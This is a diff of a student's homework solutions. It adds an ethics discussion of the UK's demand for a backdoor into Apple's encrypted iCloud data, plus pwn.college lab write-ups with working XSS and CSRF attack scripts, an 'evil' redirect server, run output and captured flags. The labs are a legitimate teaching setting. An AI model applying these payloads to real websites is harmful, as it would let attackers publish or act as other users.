@@ -20,36 +20,148 @@ pandoc src/solutions.md -o solutions.pdf -s --highlight-style=tango
 
 ## 1.2.i
 
-- **Apple**: Their reputation and the public's trust in their products are both at stake. However, so is their time, money, and possibly their ability to operate in the UK depending on how vindictive the UK government would be.  
-- **UK Home Office**: Their reputation is also at stake; asking a major tech player to let you look at confidential information at any time with no checks is a really bad look. The trust from UK citizens that the government is working for its people and not its own ends is also at risk here. Even still, they must have had a good reason to make this kind of request; if Apple complied, it would make investigations, surveillance, and information gathering much easier.  
-- **Apple users worldwide**: A backdoor like this would open *all* users' data to snooping, plus make anything that uses ADP insecure by association.
+- **Apple**: Their reputation and the public's trust in their products are both at stake. However, so is their time, money, and ability to operate in the UK.
+- **UK Home Office**: The trust of the public is at stake. However, so is the possibility of strengthening national security through access to information for investigation.
+- **Apple users worldwide**: A backdoor like this would open *all* users' data to snooping, plus make any service that uses ADP insecure by association.
+- **All UK Citizens**: Allowing the backdoor would set a dangerous precedent for privacy in the UK.
 
 ## 1.2.ii
 
-The main technology in this issue is Apple's advanced data protection (ADP), which end-to-end encrypts users' cloud data so that not even Apple can access it. The UK government wants access to this class of data for reasons they will not specify. Of course by its definition any data encrypted with ADP is considered private information.
+The main technology in this issue is Apple's Advanced Data Protection (ADP), which end-to-end encrypts users' iCloud data so that not even Apple can access it.
 
-- **Apple**: They create the technology and its security reflects directly on the company. This backdoor would put Apple's entire (massive) userbase at risk of privacy invasion, and they have a track record of refusing to do so (even when provided a reason).  
-- **UK Home Office**: The encryption stands between the government and information they may want. They have kept pretty quiet about what they wanted to use the backdoor for, but having the ability to access sensitive information might make  investigations, surveillance, and information gathering easier.  
+- **Apple**: They create the technology and its security reflects directly on the company. This backdoor would put Apple's entire (massive) userbase at risk of privacy invasion, and they have a track record of disallowing this (even when provided a reason).
+- **UK Home Office**: The encryption stands between the government and information theat could be useful. They kept pretty quiet about what they wanted to use the backdoor for, but having the ability to access sensitive information might make investigations, law enforcement, and information gathering easier.
 - **Apple users worldwide**: Users encrypting their data with ADP might be criminals or they might be regular people. Either way, they decided to protect their data for a good reason and probably would not like the government having a backdoor to look directly into it at any time for any reason.
+- **All UK citizens**: If the UK can simply ask Apple to break their encryption, they could also ask any other big tech company for the same. This could erode UK citizens' ability to keep their data private.
 
 ## 1.2.iii
 
-The interests of Apple and its users are, as far as we are concerned in this section, the same: to maintain the security of data protected with ADP. The UK government's interests are, as far as we can tell, to snoop on and possibly gather sensitive information from Apple users. As previously mentioned, Apple has users worldwide. This includes employees of foreign governments, who might store sensitive data in their iCloud. Vallor specifically mentions harm in the form "of corporate or government espionage and misconduct" (8). This would be wonderful for the UK government, though, as there would likely be no legal channel through which they could access that information. Another possible harm: "the task of identifying a justifiable balance between well-resourced cybersecurity and other kinds of functionality" (11). What if they spend so much time sifting through decrypted pictures of genitals that they miss something much more important that wasn't even encrypted? Another harm to users: "obligations of transparency in practices that affect the well-being of other people" (11). The government probably won't be sending out letters to let users know their data was snooped on.
+- **Apple**: Vallor specifically mentions that harm can come from a lack of privacy. Weakening ADP would expose users to identity theft, extortion, espionage, and loss of autonomy that undermine the privacy a user expects from ADP. As a tech company, Apple has a responsibility to prevent these harms and minimize risks to users' data.
+- **UK Government**: The government obviously must protect its citizens. The ability to view sensitive information could be immensely useful in stopping crime, terrorism, and other threats. To the UK Home Office, the possibility of harm from the backdoor is much less important than the harm that could come from their inability to access the sensitive data.
 
-In short: Apple and its users both want the privacy of their information. The possible harms from the UK government are possible espionage and misconduct, misallocation of time on reading encrypted data, and a lack of transparency. The UK government wants access to that information. The main harm of not having it is that they could lose out on valuable information in investigation and intelligence gathering/maintenance, which could cause harm to the government, its citizens, and the UK itself.
 
 ## 1.2.iv
+The main tension is between privacy and autonomy for the users against safety and security for the government. 
 
-If it's not obvious yet, I side with Apple and its users. Here is my reasoning:
+The possible harms from having a backdoor are immense, and uncontrollable if successfully exploited. As mentioned earlier these harms include identity theft, extortion, espionage, and loss of autonomy.
 
-- We must assume that data encrypted with ADP is sensitive, otherwise there is no reason to bother using ADP.   
-  - *Why* it's sensitive is not important – we must assume that it is. If anyone sides with the UK Home Office, I assume it's because they differ on this point.  
-- Apple appreciates that fact since they supposedly have never included a backdoor and have previously refused to break the screen locks of their products. Plus, their end-to-end encryption keeps the data secure even from Apple itself.  
-- The UK government wants access to that information. It is also likely that they would gain access to information from users outside of the UK.  
-  - They offer no explanation as to why or what they will do with it. In fact, their request for the backdoor is a shady, private, backroom dealing in and of itself.   
-  - With no proof to the contrary, we must assume they would use this information in ways that Apple users would not approve of.  
-- Therefore the UK government is in the wrong and the existence of a backdoor would be harmful.
+The harms from a lack of backdoor seem much smaller. Let's not forget that the UK government already has an array of investigative tools that work without this backdoor. This intrustion also cannot be limited to only suspects under investigation or only citizens of the UK, which opens the door to exploitation and leaks.
+
+If we consider the difference between these levels of risk, Apple's refusal is reasonable and the correct ethical choice.
+
 
 
 # 2
 ## 2.1
+This script is based on the code for XSS 6 from class.
+```python
+# xss2.py
+import requests
+from pwn import *
+
+session = requests.Session()
+
+content = """
+<script>alert("PWNED")</script>
+"""
+
+send = session.post("http://challenge.localhost:80/",data={
+    'content': content,
+})
+assert send.ok
+
+p = process("/challenge/victim")
+
+print(p.recvall().decode())
+```
+
+- `requests.Session()` creates a Session object so we can send requests.
+- We put the payload into `content`. Since the server doesn't check this input at all, we can simply add an HTML element and it will show up as if it were part of the page. Here we send a `<script>` block with the JavaScript `alert` function.
+- `session.post` creates a post request to the server with the payload in the `content` field of the form. We check that the request succeeded for debugging purposes.
+- We use pwntools to simulate the victim. We simply run `/challenge/victim` and print all of its output.
+
+We open `tmux` and run `/challenge/server` in one pane and `python xss2.py` in another, and get the output:
+```
+hacker@web-security~xss-2:~$ python css6.py
+[+] Starting local process '/challenge/victim': pid 1399
+[+] Receiving all data: Done (453B)
+[*] Process '/challenge/victim' stopped with exit code 0 (pid 1399)
+[...]
+Alert triggered! Your reward:
+pwn.college{0CbB7SeAcgvKFFVhH1Su7DVnm7W.QX3cTN2wiM2kzMzEzW}
+```
+
+# 2.2
+This is `mine`, my evil server. It's a minimal version of `/challenge/server`.
+```python
+#!/usr/bin/exec-suid -- /usr/bin/python3 -I
+
+import flask
+
+app = flask.Flask(__name__)
+
+@app.route("/", methods=["GET"])
+def challenge_get():
+    return redirect("http://challenge.localhost:80/publish")
+
+app.config['SERVER_NAME'] = "hacker.localhost"
+app.run("hacker.localhost", 1337)
+```
+
+On a GET request to the root directory, `mine` simply redirects the user to `http://challenge.localhost:80/publish`, which publishes all of the visitor's drafts. It is hosted at `http://hacker.localhost:1337/`, which the victim visits.
+
+We also have `csrf1.py`, again based on XSS 6:
+```python
+import requests
+from pwn import *
+
+session = requests.Session()
+
+p = process("/challenge/victim")
+
+print(p.recvall().decode())
+
+# login
+login_res = session.post("http://challenge.localhost:80/login",data={
+    'username': 'hacker',
+    'password': '1337',
+})
+assert login_res.ok
+
+res = session.get("http://challenge.localhost:80/")
+print(res.text)
+```
+This automates running the victim script and printing the result.
+
+- We have to run the victim first this time so we can steal their cookies. The victim script and my evil server do all of the important work here.
+- Login as hacker to view the forum.
+- Make sure the login is ok for debugging purposes.
+- Print the source of the webpage we get after logging in.
+
+
+Now we can complete the exploit. Run `tmux`. In one pane, run `/challenge/server`; in another, run `python mine`; in a third, run `csrf1.py`.
+
+```
+hacker@web-security~csrf-1:~$ python csrf1.py
+[+] Starting local process '/challenge/victim': pid 496
+[+] Receiving all data: Done (504B)
+[*] Process '/challenge/victim' stopped with exit code 0 (pid 496)
+[...]
+Visiting http://challenge.localhost:80/
+Logging in as admin...
+Logged in!
+Visiting the attacker's website (http://hacker.localhost:1337/)...
+Visited! Go check if the attack worked!
+
+<html><body>
+Welcome to pwnpost, now XSS-free (for admin, at least)!<hr>
+
+            <form action=draft method=post>
+              Post:<textarea name=content>Write something!</textarea>
+              <input type=checkbox name=publish>Publish
+              <input type=submit value=Save>
+            </form><br><a href=publish>Publish your drafts!</a><hr>
+        <h2>Author: admin</h2>pwn.college{syJwGcV2knwlFq6fpptcaqkd61Y.QX3kzMzwiM2kzMzEzW}<hr>
+</body></html>
+```
+From this we can extract our flag, `pwn.college{syJwGcV2knwlFq6fpptcaqkd61Y.QX3kzMzwiM2kzMzEzW}`.
